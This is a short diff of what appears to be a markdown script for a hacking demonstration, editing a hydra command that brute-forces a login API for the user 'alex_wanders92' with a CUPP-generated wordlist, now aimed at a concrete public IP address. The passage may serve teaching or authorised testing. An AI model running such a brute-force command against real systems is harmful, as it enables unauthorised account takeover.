@@ -192,8 +192,8 @@ cd cupp && python3 cupp.py -i
 | 60:23–60:25 | Quick recap of what just happened technically |
 
 ```bash
-hydra -l alex_wanders92 -P wordlist.txt <ec2-public-ip> https-post-form \
-"/api/login:username=^USER^&password=^PASS^:Invalid credentials" -s 443
+hydra -l alex_wanders92 -P wordlist.txt 16.171.134.81 http-post-form \
+  "/api/login:username=^USER^&password=^PASS^:Invalid credentials" -f -V
 ```
 
 ---
